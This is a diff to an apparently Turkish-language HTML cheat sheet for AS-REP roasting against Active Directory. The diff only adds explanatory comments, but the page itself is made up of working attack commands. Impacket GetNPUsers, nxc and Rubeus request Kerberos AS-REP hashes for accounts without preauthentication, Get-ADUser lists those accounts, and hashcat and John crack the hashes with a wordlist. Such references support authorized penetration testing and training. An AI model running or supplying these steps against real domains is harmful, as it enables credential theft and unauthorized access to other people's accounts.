@@ -380,7 +380,8 @@
 
           <div class="cmd">
             <h3><span class="n">2</span>AS-REP'leri al</h3>
-            <div class="code" data-lang="bash"><pre><code>impacket-GetNPUsers corp.local/jdoe:'Winter2025!' -dc-ip 10.0.0.10 -request -outputfile asreproast_hashes.txt
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># preauth'u kapalı hesaplar için AS-REP ister, hash'leri dosyaya yazar</span>
+impacket-GetNPUsers corp.local/jdoe:'Winter2025!' -dc-ip 10.0.0.10 -request -outputfile asreproast_hashes.txt
 
 <span class="cm"># credential olmadan, kullanıcı listesiyle</span>
 impacket-GetNPUsers corp.local/ -usersfile users.txt -no-pass -dc-ip 10.0.0.10 -outputfile asreproast_hashes.txt
@@ -392,7 +393,8 @@ nxc ldap 10.0.0.10 -u users.txt -p '' --asreproast asreproast_hashes.txt</code><
 
           <div class="cmd">
             <h3><span class="n">3</span>Kır</h3>
-            <div class="code" data-lang="bash"><pre><code>hashcat -m 18200 asreproast_hashes.txt /usr/share/wordlists/rockyou.txt
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># 18200: AS-REP (RC4)</span>
+hashcat -m 18200 asreproast_hashes.txt /usr/share/wordlists/rockyou.txt
 
 <span class="cm"># John the Ripper</span>
 john --format=krb5asrep --wordlist=/usr/share/wordlists/rockyou.txt asreproast_hashes.txt</code></pre></div>
@@ -402,12 +404,14 @@ john --format=krb5asrep --wordlist=/usr/share/wordlists/rockyou.txt asreproast_h
         <div class="tab-panel" role="tabpanel" id="panel-windows" aria-labelledby="tab-windows" hidden>
           <div class="cmd">
             <h3><span class="n">1</span>Preauth'u kapalı hesapları listele</h3>
-            <div class="code" data-lang="powershell"><pre><code>Get-ADUser -Filter {DoesNotRequirePreAuth -eq $true} | Select-Object SamAccountName</code></pre></div>
+            <div class="code" data-lang="powershell"><pre><code><span class="cm"># "Do not require Kerberos preauthentication" işaretli hesaplar</span>
+Get-ADUser -Filter {DoesNotRequirePreAuth -eq $true} | Select-Object SamAccountName</code></pre></div>
           </div>
 
           <div class="cmd">
             <h3><span class="n">2</span>AS-REP'leri al</h3>
-            <div class="code" data-lang="cmd"><pre><code>Rubeus.exe asreproast /format:hashcat /outfile:asreproast_hashes.txt /nowrap
+            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: preauth'u kapalı bütün hesaplar için AS-REP ister</span>
+Rubeus.exe asreproast /format:hashcat /outfile:asreproast_hashes.txt /nowrap
 
 <span class="cm">:: tek hesap</span>
 Rubeus.exe asreproast /user:svc_backup /format:hashcat /nowrap</code></pre></div>
@@ -415,7 +419,8 @@ Rubeus.exe asreproast /user:svc_backup /format:hashcat /nowrap</code></pre></div
 
           <div class="cmd">
             <h3><span class="n">3</span>Kır</h3>
-            <div class="code" data-lang="cmd"><pre><code>hashcat.exe -m 18200 asreproast_hashes.txt rockyou.txt
+            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: 18200: AS-REP (RC4)</span>
+hashcat.exe -m 18200 asreproast_hashes.txt rockyou.txt
 
 <span class="cm">:: John the Ripper</span>
 john.exe --format=krb5asrep --wordlist=rockyou.txt asreproast_hashes.txt</code></pre></div>
